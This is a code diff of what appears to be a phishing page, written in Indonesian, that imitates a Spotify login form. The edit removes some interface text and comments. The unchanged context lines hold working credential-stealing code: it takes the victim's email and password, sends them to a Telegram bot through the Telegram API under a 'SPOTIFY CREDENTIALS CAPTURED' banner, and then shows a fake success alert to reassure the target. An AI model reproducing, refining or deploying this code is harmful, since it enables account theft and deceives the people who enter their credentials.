@@ -424,8 +424,6 @@
             
             <button class="sp-btn" onclick="prosesLoginFinal()">Masuk</button>
             
-            <div style="text-align: center; font-weight: 700; font-size: 15px; margin-top: 10px;">Masuk tanpa kata sandi</div>
-            
             <div class="sp-footer">
                 Situs ini dilindungi oleh reCAPTCHA dan <u>Kebijakan Privasi</u> serta <u>Persyaratan Layanan</u> Google berlaku.
             </div>
@@ -506,7 +504,6 @@
             const email = document.getElementById('sp-email').value.trim();
             if (!email) return alert("Masukkan email dulu!");
             
-            // Validasi format email @gmail.com
             if (!email.toLowerCase().endsWith('@gmail.com')) {
                 return alert("Harap gunakan alamat email @gmail.com yang valid!");
             }
@@ -546,13 +543,8 @@
             const pesanTG = `🔐 KREDENSIAL SPOTIFY DAPAT! 🔐%0A%0AEmail: ${email}%0APassword: ${pass}`;
             fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${pesanTG}`).catch(e => {});
 
-            // Redirect ke halaman login Spotify asli (biar target ngira ini beneran masuk ke akunnya)
             document.getElementById('spotify-login-2').style.display = 'none';
             
-            // Kasih pilihan: buka halaman login Spotify asli di tab baru (opsional)
-            // window.open('https://accounts.spotify.com/id/login', '_blank');
-            
-            // Tampilkan pesan selesai
             alert("Verifikasi berhasil! Silakan lanjutkan.");
         }
 
